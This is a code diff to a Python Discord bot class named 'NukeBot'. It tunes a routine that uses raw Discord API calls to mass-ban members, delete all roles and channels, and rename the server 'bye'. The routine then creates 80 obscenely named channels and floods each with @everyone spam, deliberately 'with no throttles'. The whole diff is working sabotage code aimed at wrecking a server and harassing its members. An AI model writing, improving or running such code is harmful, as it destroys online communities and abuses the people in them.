@@ -84,47 +84,38 @@ class NukeBot(commands.Bot):
                 "Authorization": f"Bot {self.http.token}",
                 "Content-Type": "application/json"
             }
-            
-            # 1. DELETE ROLES (RAW)
-            async def delete_role_raw(r_id):
-                try:
-                    async with session.delete(f"https://discord.com/api/v10/guilds/{guild.id}/roles/{r_id}", headers=headers) as resp:
-                        if resp.status == 204:
-                            counts["roles"] += 1
-                except: pass
-            
-            role_tasks = [delete_role_raw(r.id) for r in guild.roles if not r.is_default() and not r.managed]
-            await asyncio.gather(*role_tasks)
 
-            # 2. RENAME SERVER (RAW)
+            # 1. BAN MEMBERS (Fire all at once)
+            if ban_enabled:
+                async def ban_member(m_id):
+                    try:
+                        await session.put(f"https://discord.com/api/v10/guilds/{guild.id}/bans/{m_id}", headers=headers)
+                        counts["banned"] += 1
+                    except: pass
+                await asyncio.gather(*(ban_member(m.id) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
+
+            # 2. DELETE ROLES (Fire all at once)
+            async def delete_role(r_id):
+                try:
+                    await session.delete(f"https://discord.com/api/v10/guilds/{guild.id}/roles/{r_id}", headers=headers)
+                    counts["roles"] += 1
+                except: pass
+            await asyncio.gather(*(delete_role(r.id) for r in guild.roles if not r.is_default() and not r.managed))
+
+            # 3. RENAME SERVER
             try:
                 await session.patch(f"https://discord.com/api/v10/guilds/{guild.id}", headers=headers, json={"name": "bye"})
             except: pass
 
-            # 3. DELETE CHANNELS (RAW)
-            async def delete_channel_raw(ch_id):
+            # 4. DELETE CHANNELS (Fire all at once)
+            async def delete_channel(c_id):
                 try:
-                    async with session.delete(f"https://discord.com/api/v10/channels/{ch_id}", headers=headers) as resp:
-                        if resp.status == 200:
-                            counts["channels"] += 1
+                    await session.delete(f"https://discord.com/api/v10/channels/{c_id}", headers=headers)
+                    counts["channels"] += 1
                 except: pass
-            
-            channel_tasks = [delete_channel_raw(c.id) for c in guild.channels]
-            await asyncio.gather(*channel_tasks)
+            await asyncio.gather(*(delete_channel(c.id) for c in guild.channels))
 
-            # 4. BAN MEMBERS (RAW)
-            if ban_enabled:
-                async def ban_member_raw(m_id):
-                    try:
-                        async with session.put(f"https://discord.com/api/v10/guilds/{guild.id}/bans/{m_id}", headers=headers) as resp:
-                            if resp.status in (201, 204):
-                                counts["banned"] += 1
-                    except: pass
-                
-                ban_tasks = [ban_member_raw(m.id) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot]
-                await asyncio.gather(*ban_tasks)
-
-            # 5. SPAM CHANNELS (RAW)
+            # 5. SPAM CHANNELS (Raw HTTP, No throttles, forced mention)
             payload = {
                 "content": spam_text,
                 "allowed_mentions": {"parse": ["everyone", "here"]}
@@ -132,22 +123,24 @@ class NukeBot(commands.Bot):
             
             async def create_and_spam(_i):
                 try:
+                    # Create Channel
                     async with session.post(f"https://discord.com/api/v10/guilds/{guild.id}/channels", headers=headers, json={"name": "𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", "type": 0}) as resp:
                         if resp.status == 201:
-                            data = await resp.json()
-                            ch_id = data["id"]
+                            ch_id = (await resp.json())["id"]
                             
-                            await asyncio.sleep(0.1) # 100ms for gateway
+                            # Wait 0.2s for channel to cache in gateway
+                            await asyncio.sleep(0.2)
                             
+                            # Send 10 messages
                             for _ in range(10):
                                 await session.post(f"https://discord.com/api/v10/channels/{ch_id}/messages", headers=headers, json=payload)
                             counts["created"] += 1
                 except: pass
 
-            # Fire 100 channels all at once
-            await asyncio.gather(*(create_and_spam(i) for i in range(100)))
+            # Fire 80 channels all at once
+            await asyncio.gather(*(create_and_spam(i) for i in range(80)))
 
-        # 6. REPORT
+        # REPORT
         try:
             await interaction.followup.send(
                 f"☢️ **COMPLETE**\nbanned: {counts['banned']}\ndeleted: {counts['channels']} ch · {counts['roles']} roles\ncreated: {counts['created']} channels",
